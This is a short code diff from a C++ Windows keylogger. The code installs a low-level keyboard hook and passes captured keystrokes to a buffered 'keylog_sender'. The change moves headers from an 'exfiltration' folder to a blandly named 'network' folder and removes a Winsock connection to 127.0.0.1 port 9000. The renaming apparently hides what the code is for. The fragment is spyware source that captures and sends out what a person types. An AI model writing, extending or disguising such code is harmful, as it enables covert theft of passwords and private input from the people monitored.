@@ -4,8 +4,7 @@
 #include <string>
 #include "qwerty.h"
 #include <fstream>
-#include "../exfiltration/buffered_sender.h"
-#include "../exfiltration/winsockClient.h"
+#include "../network/buffered_sender.h"
 
 HHOOK g_hKeyboardHook = nullptr;
 BufferedSender keylog_sender(64, 3000);
@@ -103,10 +102,6 @@ LRESULT CALLBACK LowLevelKeyboardProc(int nCode, WPARAM wParam, LPARAM lParam)
 
 void InstallHook() {
 
-	if (!InitializeWinsockClient("127.0.0.1", 9000)) {
-		return;
-	}
-
 	// hooks the low level keyboard driver.
 	// https://learn.microsoft.com/en-us/windows/win32/api/winuser/nf-winuser-callnexthookex
 	g_hKeyboardHook = SetWindowsHookEx(
@@ -141,5 +136,4 @@ void InstallHook() {
 	keylog_sender.StopAutoFlush();
 	keylog_sender.FlushRemaining();
 	UnhookWindowsHookEx(g_hKeyboardHook);
-	CloseWinsockClient();
 }
